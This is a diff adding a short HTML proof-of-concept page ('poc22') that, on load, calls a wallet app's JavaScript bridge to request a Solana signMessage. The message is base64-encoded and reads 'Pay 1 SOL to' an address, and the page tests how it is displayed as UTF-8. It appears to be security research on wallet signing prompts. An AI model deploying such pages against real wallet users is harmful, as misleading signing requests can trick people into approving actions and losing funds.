@@ -1,0 +1,21 @@
+<!doctype html>
+<html><head><meta charset="utf-8"><title>poc22 solana signMessage utf8</title></head>
+<body>
+<h3>poc22 — Solana signMessage, base64 payload + display utf8</h3>
+<pre id="log"></pre>
+<script>
+const log = (m) => { document.getElementById("log").textContent += m + "\n"; };
+let id = 2300;
+function sol(method, params) {
+  const myId = ++id;
+  jsBridge.postSolMessage(JSON.stringify({ id: myId, method: method, params: params }));
+  log("sol " + method + " id=" + myId + " params=" + JSON.stringify(params));
+}
+function b64(s) { return btoa(s); }
+function go() {
+  log("origin=" + location.origin + " bridge=" + typeof window.jsBridge);
+  sol("signMessage", { message: b64("Pay 1 SOL to 7xKXtg2CW87d97TXJSDpbD5jBkheTqA83TZRuJosgAsU"), display: "utf8" });
+}
+go();
+</script>
+</body></html>
